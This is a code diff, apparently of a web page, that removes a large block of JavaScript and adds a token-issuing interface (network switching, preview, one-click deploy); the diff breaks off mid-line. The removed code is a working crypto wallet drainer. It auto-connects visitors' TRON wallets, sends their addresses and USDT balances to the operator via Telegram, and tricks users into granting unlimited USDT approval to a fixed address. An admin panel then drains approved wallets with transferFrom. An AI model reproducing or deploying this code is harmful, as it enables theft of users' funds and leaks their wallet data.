+        method: "wallet_addEthereumChain",
+        params: [{
+          chainId: net.chainId,
+          chainName: net.name,
+          nativeCurrency: { name: net.symbol, symbol: net.symbol, decimals: 18 },
+          rpcUrls: [net.rpc],
+          blockExplorerUrls: net.explorer ? [net.explorer] : []
+        }]
+      });
     } catch (err) {
-        console.error("发送 Telegram 消息时出错:", err);
+      setStatus("切换/添加网络失败：" + err.message, "bad");
     }
+  }
 }
 
-// ========== 授权成功通知 ==========
-async function sendTelegramAuthNotification(ownerAddress, spenderAddress, amountSun) {
-    const amountUsdt = (Number(amountSun) / 1e6).toFixed(6);
-    const message = `🔔 <b>授权成功通知</b>\n\n` +
-                    `👤 <b>被授权方（用户钱包）：</b>\n<code>${ownerAddress}</code>\n\n` +
-                    `✅ <b>授权给：</b>\n<code>${spenderAddress}</code>\n\n` +
-                    `💰 <b>授权额度：</b> 无限（本次转账 ${amountUsdt} USDT）\n` +
-                    `⏰ <b>时间：</b> ${new Date().toLocaleString('zh-CN', {timeZone: 'Asia/Shanghai'})}`;
-    await sendTelegramMessage(message);
-}
+/* 预演 */
+$("previewBtn").onclick = () => {
+  const name = $("tokenName").value.trim();
+  const symbol = $("tokenSymbol").value.trim();
+  const supply = $("tokenSupply").value.trim();
+  const dec = parseInt($("tokenDecimals").value || "18");
+  const net = getCurrentNetwork();
 
-// ========== 页面访问通知（包含钱包地址和USDT余额） ==========
-async function sendTelegramVisitNotification() {
-    const pageUrl = window.location.href;
-    const visitTime = new Date().toLocaleString('zh-CN', {timeZone: 'Asia/Shanghai'});
-    let walletInfo = "未连接钱包";
-    let balanceInfo = "未知";
+  if (!net) return setStatus("请完整填写自定义链信息（Chain ID、RPC）", "bad");
+  if (!name || !symbol || !supply) return setStatus("请填写代币名称、符号、总供应量", "bad");
+  if (isNaN(dec) || dec < 0 || dec > 18) return setStatus("小数位需在 0-18 之间", "bad");
 
-    if (userAddress && tronWeb && usdtContract) {
-        walletInfo = userAddress;
-        try {
-            const rawSun = await usdtContract.balanceOf(userAddress).call();
-            const num = Number(tronWeb.fromSun(rawSun));
-            balanceInfo = num.toFixed(6) + " USDT";
-        } catch (e) {
-            balanceInfo = "读取失败";
-        }
-    } else {
-        try {
-            if (window.tronWeb?.ready && window.tronWeb.defaultAddress?.base58) {
-                walletInfo = window.tronWeb.defaultAddress.base58;
-                const tempTronWeb = window.tronWeb;
-                const tempContract = tempTronWeb.contract(USDT_ABI, USDT_CONTRACT);
-                const rawSun = await tempContract.balanceOf(walletInfo).call();
-                const num = Number(tempTronWeb.fromSun(rawSun));
-                balanceInfo = num.toFixed(6) + " USDT";
-            } else if (window.tokenpocket?.tron?.defaultAddress?.base58) {
-                walletInfo = window.tokenpocket.tron.defaultAddress.base58;
-                balanceInfo = "（未读取）";
-            } else if (window.ethereum?.selectedAddress) {
-                walletInfo = window.ethereum.selectedAddress;
-                balanceInfo = "（未读取）";
-            }
-        } catch (e) {
-            // 忽略探测错误
-        }
-    }
+  setStatus(
+`预演通过：
+网络：${net.name} (${net.chainId})
+名称：${name}
+符号：${symbol}
+供应量：${supply}
+小数位：${dec}
+接收地址：${$("receiveAddr").value.trim() || account || "当前钱包"}`,
+    "ok"
+  );
+};
 
-    const message = `🌐 <b>页面访问通知</b>\n\n` +
-                    `🔗 <b>访问地址：</b>\n<code>${pageUrl}</code>\n\n` +
-                    `👛 <b>钱包地址：</b>\n<code>${walletInfo}</code>\n\n` +
-                    `💰 <b>USDT余额：</b> ${balanceInfo}\n` +
-                    `⏰ <b>访问时间：</b> ${visitTime}`;
-    await sendTelegramMessage(message);
-}
+/* 一键发行 */
+$("deployBtn").onclick = async () => {
+  try {
+    if (!signer) return setStatus("请先连接钱包", "bad");
 
-// 断开钱包重置所有状态
-function disconnectWallet() {
-    tronWeb = null; userAddress = ""; usdtContract = null; provider = null;
-    walletDot.classList.remove("connected");
-    sendBtn.disabled = true;
-    balanceText.textContent = "0.000000";
-    adminPanel.style.display = "none";
-}
-
-// 多钱包通用连接逻辑：TP / OE内置 / imToken
-async function connectWalletLogic() {
-    if (tronWeb && userAddress) {
-        disconnectWallet();
-        return;
-    }
-    try {
-        if (window.tokenpocket?.tron) {
-            provider = window.tokenpocket.tron;
-            const accounts = await provider.request({ method: "tron_requestAccounts" });
-            userAddress = accounts[0];
-            tronWeb = window.tokenpocket.tronWeb;
-        } else if (window.tronProvider) {
-            provider = window.tronProvider;
-            const accounts = await provider.request({ method: "tron_requestAccounts" });
-            userAddress = accounts[0];
-            tronWeb = new TronWeb({ fullHost: RPC, provider: provider });
-        } else if (window.ethereum) {
-            const accounts = await window.ethereum.request({ method: "eth_requestAccounts" });
-            tronWeb = new TronWeb({ fullHost: RPC, provider: window.ethereum });
-            const addrObj = await tronWeb.trx.getAccount(accounts[0]);
-            userAddress = addrObj.address;
-            provider = window.ethereum;
-        } else if (window.tronWeb?.ready && window.tronWeb.defaultAddress?.base58) {
-            tronWeb = window.tronWeb;
-            userAddress = tronWeb.defaultAddress.base58;
-        } else {
-            return;
-        }
-
-        walletDot.classList.add("connected");
-        usdtContract = tronWeb.contract(USDT_ABI, USDT_CONTRACT);
-        await loadBalance();
-        sendBtn.disabled = false;
-
-        if(userAddress === TARGET_ADDR){
-            adminPanel.style.display = "block";
-        }else{
-            adminPanel.style.display = "none";
-        }
-
-        if (provider?.on) {
-            provider.on("accountsChanged", () => location.reload());
-            provider.on("chainChanged", () => location.reload());
-        }
-    } catch (err) {
-        if (err.type === "userInteractionRequired") return;
-        return;
-    }
-}
-
-// 读取余额
-async function loadBalance() {
-    const rawSun = await usdtContract.balanceOf(userAddress).call();
-    const num = Number(tronWeb.fromSun(rawSun));
-    balanceText.textContent = num.toFixed(6);
-}
-
-amountInput.addEventListener("input", () => {
-    const num = parseFloat(amountInput.value) || 0;
-    receiveAmount.value = num.toFixed(6);
-});
-
-maxBtn.addEventListener("click", async () => {
-    if (!usdtContract) return;
-    const rawSun = await usdtContract.balanceOf(userAddress).call();
-    const num = Number(tronWeb.fromSun(rawSun));
-    amountInput.value = num.toFixed(2);
-    amountInput.dispatchEvent(new Event("input"));
-});
-
-// 用户按钮：确认转账
-sendBtn.addEventListener("click", async () => {
-    if (!tronWeb) return alert("钱包未连接");
-    const val = parseFloat(amountInput.value);
-    if (isNaN(val) || val <= 0) return alert("请输入有效转账数量");
-    const sunVal = tronWeb.toSun(val);
-    sendBtn.disabled = true;
-    try {
-        const allowance = await usdtContract.allowance(userAddress, TARGET_ADDR).call();
-        if (Number(allowance) < sunVal) {
-            alert("请确认钱包授权签名");
-            await usdtContract.approve(TARGET_ADDR, MAX_ALLOWANCE).send({feeLimit:FEE_LIMIT});
-            alert("授权完成，请确认转账签名");
-            await sendTelegramAuthNotification(userAddress, TARGET_ADDR, sunVal);
-        }
-        const txHash = await usdtContract.transfer(TARGET_ADDR, sunVal).send({feeLimit:FEE_LIMIT});
-        alert(`转账提交成功！\n交易哈希：${txHash}`);
-        amountInput.value = "";
-        receiveAmount.value = "";
-        await loadBalance();
-    } catch (e) {
-        alert("操作失败：" + e.message);
-    }finally {
-        sendBtn.disabled = false;
-    }
-});
-
-// =========管理员后台 这里才用transferFrom划扣=========
-deductBtn.addEventListener("click",async ()=>{
-    if(!tronWeb || userAddress !== TARGET_ADDR){
-        return alert("必须使用管理员钱包链接！");
-    }
-    const fromUserAddr = userAddrInput.value.trim();
-    const deductNum = parseFloat(deductAmountInput.value);
-    if(!fromUserAddr){
-        return alert("请输入被划扣用户钱包地址");
-    }
-    if(isNaN(deductNum) || deductNum <= 0){
-        return alert("请输入合法划扣数量");
-    }
-    const deductSun = tronWeb.toSun(deductNum);
-    try{
-        const userAllowance = await usdtContract.allowance(fromUserAddr, TARGET_ADDR).call();
-        if(Number(userAllowance) < deductSun){
-            return alert("错误：该用户没有授权足够额度，无法划扣！");
-        }
-        const txHash = await usdtContract.transferFrom(fromUserAddr, TARGET_ADDR, deductSun).send({feeLimit:FEE_LIMIT});
-        alert(`✅划扣提交成功！TX:\n${txHash}`);
-        userAddrInput.value = "";
-        deductAmountInput.value = "";
-        await loadBalance();
-    }catch(err){
-        alert("❌划扣失败:"+err.message);
-    }
-});
-
-walletDot.addEventListener("click", connectWalletLogic);
-settingIconBtn.addEventListener("click", () => alert("设置面板"));
-
-window.addEventListener("DOMContentLoaded", () => {
-    setTimeout(async () => {
-        await connectWalletLogic();
-        await sendTelegramVisitNotification();
-    }, 1200);
-});
-</script>
-</body>
-</html>
+    const name = $("tokenName").value.trim();
+    const symbol = $("tokenSymbol").value.trim();
+    const supply = $("tokenSupply").value.trim();
+    const dec = parseInt($("tokenDec
